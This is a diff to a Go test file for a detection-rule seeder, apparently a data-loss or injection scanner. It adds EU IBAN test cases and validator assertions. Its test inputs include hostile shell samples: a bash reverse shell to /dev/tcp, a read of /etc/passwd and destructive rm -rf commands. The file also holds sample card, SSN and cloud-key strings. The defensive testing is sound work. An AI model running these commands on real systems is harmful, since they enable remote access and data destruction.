@@ -113,6 +113,13 @@ func TestSeeder(t *testing.T) {
 		{"EU Email invalid", "rule:eu-email", "not-an-email", false},
 		{"EU Phone quoted", "rule:eu-phone", `{"phone": "+49 15112345678"}`, true},
 		{"EU Card hyphenated", "rule:eu-credit-card", "4532-0151-1283-0366", true},
+		{"EU IBAN Spain compact", "rule:eu-iban", "ES6210169658680581573550", true},
+		{"EU IBAN UK compact", "rule:eu-iban", "GB94LWIQ85682035558566", true},
+		{"EU IBAN Germany spaced in sentence", "rule:eu-iban", "Transfer to DE89 3704 0044 0532 0130 00 by Friday", true},
+		{"EU IBAN Spain spaced in sentence", "rule:eu-iban", "ES91 2100 0418 4502 0005 1332 for rent", true},
+		{"EU IBAN rejects lowercase prefix", "rule:eu-iban", "no12 3456 7890 123", false},
+		{"EU IBAN does not shadow TR", "rule:eu-iban", "TR33 0006 1005 1978 6457 8413 26", false},
+		{"EU IBAN does not shadow QA", "rule:eu-iban", "QA58DOHB00001234567890ABCDEFG", false},
 
 		// Cloud Secrets
 		{"AWS Access Key valid", "rule:cloud-aws-key", "AKIAIOSFODNN7EXAMPLE", true},
@@ -136,7 +143,7 @@ func TestSeeder(t *testing.T) {
 		{"Cmd Chaining Pipe cat", "rule:cmd-chaining-pipe", "; cat /etc/passwd", true},
 		{"Cmd Chaining Pipe rm", "rule:cmd-chaining-pipe", "&& rm -rf /tmp/data", true},
 		{"Cmd Substitution $(...)", "rule:cmd-substitution", "echo $(whoami)", true},
-		{"Cmd Substitution `...`", "rule:cmd-substitution", "echo `id`", true},
+		{"Cmd Substitution `...`", "rule:cmd-substitution", "echo `whoami`", true},
 		{"Cmd Reverse Shell", "rule:cmd-reverse-shell", "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1", true},
 		{"Cmd Destructive rm", "rule:cmd-destructive-rm", "rm -rf /var/log/*", true},
 
@@ -176,6 +183,13 @@ func TestSeeder(t *testing.T) {
 		{"US SSN valid", "rule:us-ssn", "SSN: 123-45-6789", true},
 		{"US SSN invalid short", "rule:us-ssn", "SSN: 12-45-6789", false},
 		{"US SSN invalid letters", "rule:us-ssn", "SSN: 12A-45-6789", false},
+	}
+
+	if got := ruleMap["rule:cmd-substitution"].Validator; got != "shell_cmd_substitution" {
+		t.Fatalf("expected rule:cmd-substitution validator shell_cmd_substitution, got %q", got)
+	}
+	if got := ruleMap["rule:eu-iban"].Validator; got != "iban_mod97" {
+		t.Fatalf("expected rule:eu-iban validator iban_mod97, got %q", got)
 	}
 
 	for _, tt := range matchTests {
